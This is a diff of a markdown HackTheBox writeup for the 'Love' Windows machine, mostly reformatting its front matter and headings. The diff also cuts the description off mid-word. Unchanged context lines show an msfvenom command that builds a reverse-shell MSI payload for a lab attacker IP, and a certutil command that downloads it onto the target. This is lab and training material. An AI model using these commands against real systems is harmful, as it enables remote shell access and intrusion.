@@ -1,6 +1,8 @@
 ---
 description: >-
-  Love HackTheBox Easy Windows machine writeup covering SQL injection (SQLI), Server Side Request Forgery (SSRF), File Upload Abuse, and Exploiting Voting System, with practical commands, foothold analysis, and privilege escalation notes.
+  Love HackTheBox Easy Windows machine writeup covering SQL injection (SQLI),
+  Server Side Request Forgery (SSRF), File Upload Abuse, and Exploiting Voting
+  System, with practical commands, foothold analy
 icon: windows
 layout:
   width: default
@@ -21,7 +23,9 @@ layout:
   actions:
     visible: true
 ---
+
 # Love HackTheBox Writeup
+
 {% embed url="https://app.hackthebox.com/machines/344" %}
 
 {% hint style="warning" %}
@@ -234,8 +238,7 @@ To take advantage of this vulnerability, we will create a `.msi` file that, once
 msfvenom -p windows/x64/shell_reverse_tcp LHOST=10.10.14.10 LPORT=443 --platform windows -a x64 -f msi -o reverse.msi
 ```
 
-**Transfer from.msi**\ file
-After creating the file, we must transfer it to the target machine:
+**Transfer from.msi**\ file After creating the file, we must transfer it to the target machine:
 
 ```bash
 certutil.exe -f -urlcache -split http://10.10.14.10/reverse.msi reverse.msi
